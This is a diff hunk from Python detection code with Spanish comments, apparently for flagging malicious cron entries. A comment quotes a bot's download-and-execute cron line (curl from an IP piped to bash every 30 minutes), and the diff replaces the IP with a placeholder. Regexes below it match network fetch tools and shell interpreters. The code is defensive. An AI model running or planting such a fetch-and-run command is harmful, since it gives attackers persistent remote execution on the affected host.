@@ -586,7 +586,7 @@ def _diff(before: Parsed | None, after: Parsed | None) -> tuple[tuple, tuple]:
 
 
 # Una línea que trae código de la red (o lo desempaqueta) y lo ejecuta, o abre un canal hacia fuera: lo que deja un
-# bot en cron (señuelo, B83: `curl -s 195.24.237.240/.x/black3 | bash` cada 30 min). Ningún administrador programa
+# bot en cron (servidor de pruebas, B83: `curl -s <IP>/.x/black3 | bash` cada 30 min). Ningún administrador programa
 # eso: lo que instala un paquete va por el gestor de paquetes, no por una tubería a un intérprete.
 _FETCH = r"(?:curl|wget|fetch|lwp-download|lwp-request|GET|tftp|ftp|python3?\s+-c\s+\S*urllib|busybox\s+wget)"
 _SHELLS = r"(?:sudo\s+)?(?:/\S*/)?(?:ba|da|z|k|c|tc|fi)?sh\b|(?:/\S*/)?(?:python[0-9.]*|perl|php|ruby|node)\b"
